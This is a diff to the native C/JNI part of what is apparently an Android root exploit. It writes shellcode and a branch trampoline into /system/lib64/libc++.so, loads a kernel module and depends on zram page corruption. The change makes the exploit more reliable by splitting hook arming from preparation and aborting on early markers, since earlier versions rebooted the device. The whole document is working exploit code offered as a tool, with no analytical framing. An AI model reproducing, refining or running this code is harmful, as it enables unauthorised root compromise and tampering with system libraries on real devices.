@@ -41,7 +41,10 @@ struct PatchRestore {
     char    *shell_orig;   /* heap-allocated original shellcode bytes */
     uint64_t tramp_aligned;
     uint8_t  tramp_orig[16];
-    int      valid;
+    uint64_t hook_off;
+    uint32_t hook_insn;
+    int      prepared;     /* shellcode written, original trampoline saved */
+    int      tramp_valid;  /* arm attempted: original trampoline may be restored */
 };
 
 void reportfmt(struct Reporter *r, const char *fmt, ...) {
@@ -536,10 +539,11 @@ static int patch_ko(struct Reporter *reporter) {
     return ret;
 }
 
-static int patch_hook(const char *lib, const char *sym,
-                      char *stage_data, uint32_t stage_len, char *stage_start,
-                      char *first_inst_copy,
-                      struct Reporter *reporter, struct PatchRestore *restore) {
+static int prepare_hook(const char *lib, const char *sym,
+                        char *stage_data, uint32_t stage_len, char *stage_start,
+                        char *first_inst_copy,
+                        struct Reporter *reporter, struct PatchRestore *restore) {
+    if (!restore) return -1;
     uint64_t hook_off, shell_off; uint32_t first_insn;
     if (find_hook_target(lib, sym, &hook_off, &shell_off, &first_insn, reporter)) {
         REPORTLN("find %s hook target failed", lib); return 1;
@@ -551,7 +555,10 @@ static int patch_hook(const char *lib, const char *sym,
     uint32_t hook_insn = BRANCH | (((shell_off + start_delta - hook_off) >> 2) & 0x3ffffff);
 
     if (first_insn == hook_insn) {
-        REPORTLN("%s already hooked", lib); return 0;
+        /* A fresh HZH4 attempt must never inherit an armed hook. Continuing
+         * would bypass the controlled arm/trigger checkpoints below. */
+        REPORTLN("***ABORT***: %s trampoline was already hooked", lib);
+        return 1;
     }
     uint32_t jmpback = BRANCH |
         (((hook_off + 4) - (shell_off + stage_len - 4)) >> 2 & 0x3ffffff);
@@ -561,53 +568,70 @@ static int patch_hook(const char *lib, const char *sym,
     size_t padded; char *buf = pad16(stage_data, stage_len, &padded);
     if (!buf) return -1;
 
-    if (restore) {
-        restore->lib = lib;
-        restore->shell_off = shell_off;
-        restore->shell_padded = padded;
-        restore->shell_orig = malloc(padded);
-        if (restore->shell_orig) {
-            int rfd = open(lib, O_RDONLY);
-            if (rfd < 0 || pread(rfd, restore->shell_orig, padded, (off_t)shell_off) != (ssize_t)padded) {
-                free(restore->shell_orig); restore->shell_orig = NULL;
-            }
-            if (rfd >= 0) close(rfd);
+    restore->lib = lib;
+    restore->shell_off = shell_off;
+    restore->shell_padded = padded;
+    restore->shell_orig = malloc(padded);
+    if (restore->shell_orig) {
+        int rfd = open(lib, O_RDONLY);
+        if (rfd < 0 || pread(rfd, restore->shell_orig, padded, (off_t)shell_off) != (ssize_t)padded) {
+            free(restore->shell_orig); restore->shell_orig = NULL;
         }
+        if (rfd >= 0) close(rfd);
     }
 
-    REPORTLN("* patching %s shellcode", lib);
+    REPORTLN("* patching %s shellcode (trampoline disarmed)", lib);
     int ret = patch_checked(lib, buf, padded, shell_off, reporter);
     free(buf);
     if (ret) { REPORTLN("* patching %s shellcode failed", lib); return ret; }
 
-    {
-        uint64_t aligned = hook_off & ~(uint64_t)15;
-        int pos = (int)(hook_off & 15);
-        uint8_t blk[16];
-        int fd = open(lib, O_RDONLY);
-        if (fd < 0 || pread(fd, blk, 16, (off_t)aligned) != 16) {
-            REPORTLN("pread %s trampoline block failed", lib); if (fd >= 0) close(fd); return -1;
-        }
-        close(fd);
-        if (restore) {
-            restore->tramp_aligned = aligned;
-            memcpy(restore->tramp_orig, blk, 16);
-            restore->valid = 1;
-        }
-        blk[pos+0] = (uint8_t)(hook_insn      );
-        blk[pos+1] = (uint8_t)(hook_insn >>  8);
-        blk[pos+2] = (uint8_t)(hook_insn >> 16);
-        blk[pos+3] = (uint8_t)(hook_insn >> 24);
-        REPORTLN("* patching %s trampoline at 0x%lx", lib, hook_off);
-        ret = patch_checked(lib, (char *)blk, 16, (size_t)aligned, reporter);
+    /* Save the trampoline but do not write it yet. HZH4 0.3.5 rebooted
+     * during the old 500 ms live-hook settling window with zero bad blocks
+     * and no early marker. Settle the shellcode writes before arming. */
+    uint64_t aligned = hook_off & ~(uint64_t)15;
+    int fd = open(lib, O_RDONLY);
+    if (fd < 0 || pread(fd, restore->tramp_orig, 16, (off_t)aligned) != 16) {
+        REPORTLN("pread %s trampoline block failed", lib);
+        if (fd >= 0) close(fd);
+        return -1;
     }
-    return ret;
+    close(fd);
+    restore->tramp_aligned = aligned;
+    restore->hook_off = hook_off;
+    restore->hook_insn = hook_insn;
+    restore->prepared = 1;
+    REPORTLN("* %s shellcode prepared; trampoline remains disarmed", lib);
+    return 0;
+}
+
+static int arm_hook(struct Reporter *reporter, struct PatchRestore *restore) {
+    if (!restore || !restore->prepared || !restore->lib) {
+        REPORTLN("hook arm refused: shellcode/trampoline were not prepared");
+        return -1;
+    }
+    int pos = (int)(restore->hook_off & 15);
+    uint8_t blk[16];
+    memcpy(blk, restore->tramp_orig, 16);
+    blk[pos+0] = (uint8_t)(restore->hook_insn      );
+    blk[pos+1] = (uint8_t)(restore->hook_insn >>  8);
+    blk[pos+2] = (uint8_t)(restore->hook_insn >> 16);
+    blk[pos+3] = (uint8_t)(restore->hook_insn >> 24);
+
+    /* From this point a partial write may already have armed the branch, so
+     * cleanup must restore the saved trampoline even when verification fails. */
+    restore->tramp_valid = 1;
+    REPORTLN("* patching %s trampoline at 0x%lx", restore->lib, restore->hook_off);
+    return patch_checked(restore->lib, (char *)blk, 16,
+                         (size_t)restore->tramp_aligned, reporter);
 }
 
 static void restore_hook(struct PatchRestore *r, struct Reporter *reporter) {
-    if (!r->valid) return;
-    REPORTLN("* restore trampoline in %s", r->lib);
-    patch_file_cbc(r->lib, (char *)r->tramp_orig, 16, (size_t)r->tramp_aligned, 0, reporter);
+    if (r->tramp_valid) {
+        REPORTLN("* restore trampoline in %s", r->lib);
+        patch_file_cbc(r->lib, (char *)r->tramp_orig, 16, (size_t)r->tramp_aligned, 0, reporter);
+    }
+    /* Shellcode also needs restoration when preparation or the disarmed
+     * settling phase fails before the trampoline was ever armed. */
     if (r->shell_orig) {
         REPORTLN("* restore shellcode in %s", r->lib);
         patch_file_cbc(r->lib, r->shell_orig, r->shell_padded, (size_t)r->shell_off, 0, reporter);
@@ -705,10 +729,11 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     int rc = 3;
     if (patch_ko(reporter)) goto done;
     REPORTLN("@phase native_patch_libcxx");
-    if (patch_hook("/system/lib64/libc++.so",
-                   "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
-                   libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                   reporter, &libcxx_r)) goto done;
+    if (prepare_hook("/system/lib64/libc++.so",
+                     "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+                     libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+                     reporter, &libcxx_r)) goto done;
+    REPORTLN("@phase native_libcxx_prepared");
 
     REPORTLN("@phase native_stray_check");
     rc = 2;
@@ -717,7 +742,6 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
      * stray victims stay corrupt (zram BUG_ON #133-139 proven pattern).
      * Abort disasters (>150 first-try bad blocks); the rest proceed at
      * residual risk. This gate, not retries, decides trigger-worthiness.
-     * Report it BEFORE settling: HZH4 0.3.4 rebooted inside this window.
      */
     REPORTLN("stray meter: %d round-0 bad blocks", g_round0_bad);
     if (g_round0_bad > 150) {
@@ -725,32 +749,41 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         rc = 3;
         goto done;
     }
-    REPORTLN("@phase native_settle_hook");
-    int early_df = 0, early_hook = 0, early_r0 = 0;
-    int early_r1 = 0, early_wb = 0, early_daemon = 0;
-    for (int settle = 0; settle < 50; settle++) {
-        usleep(10000);
-        if (!early_df && has_marker("/dev/df")) {
-            early_df = 1; REPORTLN("early marker: libc++ mutex acquired");
-        }
-        if (!early_hook && has_marker("/dev/dfH")) {
-            early_hook = 1; REPORTLN("early marker: hook fired before explicit trigger");
-        }
-        if (!early_r0 && has_marker("/dev/dfr0")) {
-            early_r0 = 1; REPORTLN("early marker: df_self insmod exit 0");
-        }
-        if (!early_r1 && has_marker("/dev/dfr1")) {
-            early_r1 = 1; REPORTLN("early marker: df_self insmod NONZERO");
-        }
-        if (!early_wb && has_marker("/dev/dfWB")) {
-            early_wb = 1; REPORTLN("early marker: df_self closed zram writeback");
-        }
-        if (!early_daemon && has_marker("/dev/dfm0")) {
-            early_daemon = 1; REPORTLN("early marker: root daemon serving");
-        }
-    }
-    REPORTLN("settle markers: df=%d hook=%d r0=%d r1=%d wb=%d daemon=%d",
+
+    /* HZH4 0.3.5 proved that the old live-hook 500 ms settle can reboot
+     * even with zero round-0 bad blocks and no observed early marker.
+     * Keep the trampoline disarmed during this wait. Any marker here is
+     * unexpected state, not permission to arm a second trigger. */
+    REPORTLN("@phase native_settle_pages");
+    usleep(500000);
+    int early_df = has_marker("/dev/df");
+    int early_hook = has_marker("/dev/dfH");
+    int early_r0 = has_marker("/dev/dfr0");
+    int early_r1 = has_marker("/dev/dfr1");
+    int early_wb = has_marker("/dev/dfWB");
+    int early_daemon = has_marker("/dev/dfm0");
+    if (early_df) REPORTLN("pre-arm marker: libc++ mutex exists");
+    if (early_hook) REPORTLN("pre-arm marker: hook-fire marker exists");
+    if (early_r0) REPORTLN("pre-arm marker: df_self insmod exit 0");
+    if (early_r1) REPORTLN("pre-arm marker: df_self insmod NONZERO");
+    if (early_wb) REPORTLN("pre-arm marker: zram writeback closed");
+    if (early_daemon) REPORTLN("pre-arm marker: root daemon serving");
+    REPORTLN("pre-arm markers: df=%d hook=%d r0=%d r1=%d wb=%d daemon=%d",
              early_df, early_hook, early_r0, early_r1, early_wb, early_daemon);
+    if (early_df || early_hook || early_r0 || early_r1 || early_wb || early_daemon) {
+        REPORTLN("***ABORT***: exploit markers appeared before hook arming");
+        rc = 3;
+        goto done;
+    }
+
+    /* Arm only after the page-cache wait. There is deliberately no sleep
+     * between the armed checkpoint and the explicit trigger. */
+    REPORTLN("@phase native_arm_hook");
+    if (arm_hook(reporter, &libcxx_r)) {
+        rc = 3;
+        goto done;
+    }
+    REPORTLN("@phase native_hook_armed");
     /* Log before the checkpoint: reporting that exact phase releases the
      * Java property traffic and may fire the armed hook immediately. */
     REPORTLN("* triggering...");
